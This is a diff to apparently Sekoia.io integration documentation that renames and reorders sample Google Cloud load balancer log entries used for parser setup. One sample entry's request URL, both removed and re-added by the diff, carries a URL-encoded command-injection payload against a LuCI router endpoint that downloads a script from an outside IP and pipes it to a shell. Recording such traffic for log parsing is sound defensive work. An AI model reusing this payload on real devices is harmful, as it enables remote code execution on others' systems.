@@ -4,66 +4,7 @@
 In this section, you will find examples of raw logs as generated natively by the source. These examples are provided to help integrators understand the data format before ingestion into Sekoia.io. It is crucial for setting up the correct parsing stages and ensuring that all relevant information is captured.
 
 
-=== "accept_with_port"
-
-
-    ```json
-	{
-        "httpRequest": {
-            "latency": "0.001115s",
-            "protocol": "HTTP/1.1",
-            "remoteIp": "1.2.3.4:49194",
-            "requestMethod": "GET",
-            "requestSize": "201",
-            "requestUrl": "http://example.com/cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(id%3E%60wget+-O-+http%3A%2F%2F1.1.1.1%3A88%2Ft%7Csh%3B%60)",
-            "responseSize": "155",
-            "status": 503,
-            "userAgent": "Go-http-client/1.1"
-        },
-        "insertId": "1t7m3mbf14kc7c",
-        "jsonPayload": {
-            "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
-            "backendTargetProjectNumber": "projects/111111111111",
-            "enforcedSecurityPolicy": {
-                "configuredAction": "THROTTLE",
-                "name": "policy-name",
-                "outcome": "ACCEPT",
-                "priority": 2147483646,
-                "rateLimitAction": {
-                    "key": "1.2.3.4",
-                    "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
-                }
-            },
-            "proxyStatus": "error=\"destination_unavailable\"; details=\"failed_to_pick_backend\""
-        },
-        "logName": "User1",
-        "receiveTimestamp": "2024-08-26T15:30:31.15568806Z",
-        "resource": {
-            "labels": {
-                "backend_name": "",
-                "backend_scope": "UNKNOWN",
-                "backend_scope_type": "UNKNOWN",
-                "backend_target_name": "backend-name",
-                "backend_target_type": "BACKEND_SERVICE",
-                "backend_type": "UNKNOWN",
-                "forwarding_rule_name": "forwarding_rule-name",
-                "matched_url_path_rule": "UNMATCHED",
-                "network_name": "default",
-                "project_id": "my-project",
-                "region": "europe-west9",
-                "target_proxy_name": "proxy-name",
-                "url_map_name": "url_map-name"
-            },
-            "type": "http_external_regional_lb_rule"
-        },
-        "severity": "WARNING",
-        "timestamp": "2024-08-26T15:30:27.62577Z"
-    }
-    ```
-
-
-
-=== "accepted"
+=== "test_request_accepted_001"
 
 
     ```json
@@ -125,7 +66,66 @@ In this section, you will find examples of raw logs as generated natively by the
 
 
 
-=== "denied"
+=== "test_request_accepted_002"
+
+
+    ```json
+	{
+        "httpRequest": {
+            "latency": "0.001115s",
+            "protocol": "HTTP/1.1",
+            "remoteIp": "1.2.3.4:49194",
+            "requestMethod": "GET",
+            "requestSize": "201",
+            "requestUrl": "http://example.com/cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(id%3E%60wget+-O-+http%3A%2F%2F1.1.1.1%3A88%2Ft%7Csh%3B%60)",
+            "responseSize": "155",
+            "status": 503,
+            "userAgent": "Go-http-client/1.1"
+        },
+        "insertId": "1t7m3mbf14kc7c",
+        "jsonPayload": {
+            "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+            "backendTargetProjectNumber": "projects/111111111111",
+            "enforcedSecurityPolicy": {
+                "configuredAction": "THROTTLE",
+                "name": "policy-name",
+                "outcome": "ACCEPT",
+                "priority": 2147483646,
+                "rateLimitAction": {
+                    "key": "1.2.3.4",
+                    "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
+                }
+            },
+            "proxyStatus": "error=\"destination_unavailable\"; details=\"failed_to_pick_backend\""
+        },
+        "logName": "User1",
+        "receiveTimestamp": "2024-08-26T15:30:31.15568806Z",
+        "resource": {
+            "labels": {
+                "backend_name": "",
+                "backend_scope": "UNKNOWN",
+                "backend_scope_type": "UNKNOWN",
+                "backend_target_name": "backend-name",
+                "backend_target_type": "BACKEND_SERVICE",
+                "backend_type": "UNKNOWN",
+                "forwarding_rule_name": "forwarding_rule-name",
+                "matched_url_path_rule": "UNMATCHED",
+                "network_name": "default",
+                "project_id": "my-project",
+                "region": "europe-west9",
+                "target_proxy_name": "proxy-name",
+                "url_map_name": "url_map-name"
+            },
+            "type": "http_external_regional_lb_rule"
+        },
+        "severity": "WARNING",
+        "timestamp": "2024-08-26T15:30:27.62577Z"
+    }
+    ```
+
+
+
+=== "test_request_denied_001"
 
 
     ```json
@@ -171,7 +171,7 @@ In this section, you will find examples of raw logs as generated natively by the
         },
         "timestamp": "2023-12-25T07:17:32.061039Z",
         "severity": "WARNING",
-        "logName": "projects/project_id/logs/requests",
+        "logName": "User1",
         "trace": "projects/my-project/traces/15dc480f7c7879c404b6b33843099866",
         "receiveTimestamp": "2023-12-25T07:17:33.457621996Z",
         "spanId": "25c549956d7c28e2"
